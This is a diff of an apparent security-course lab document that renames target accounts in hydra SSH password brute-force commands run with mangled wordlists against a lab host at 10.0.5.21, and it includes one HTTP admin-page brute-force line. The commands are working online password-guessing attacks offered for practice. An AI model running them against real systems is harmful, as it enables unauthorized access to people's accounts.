@@ -103,10 +103,10 @@ hydra -l samwise -P samwise.mangled.txt -s 80 -f 10.0.5.21 http-get /admin/
 * Deliverable 6.  Submit screenshots of your tool of choice reporting successful ssh password guesses of at least 3 member's linux accounts.
 * In terminal
 ```
-hydra -l bilbo -P bilbo.mangled.txt 10.0.5.21 -t 4 ssh
-hydra -l frodo -P frodo.mangled.txt 10.0.5.21 -t 4 ssh
-hydra -l pippin -P pippin.mangled.txt 10.0.5.21 -t 4 ssh
-hydra -l samwise -P samwise.mangled.txt 10.0.5.21 -t 4 ssh
+hydra -l bilbo.baggins -P bilbo.mangled.txt 10.0.5.21 -t 4 ssh
+hydra -l frodo.baggins -P frodo.mangled.txt 10.0.5.21 -t 4 ssh
+hydra -l pippin.took -P pippin.mangled.txt 10.0.5.21 -t 4 ssh
+hydra -l samwise.gamgee -P samwise.mangled.txt 10.0.5.21 -t 4 ssh
 
 
 
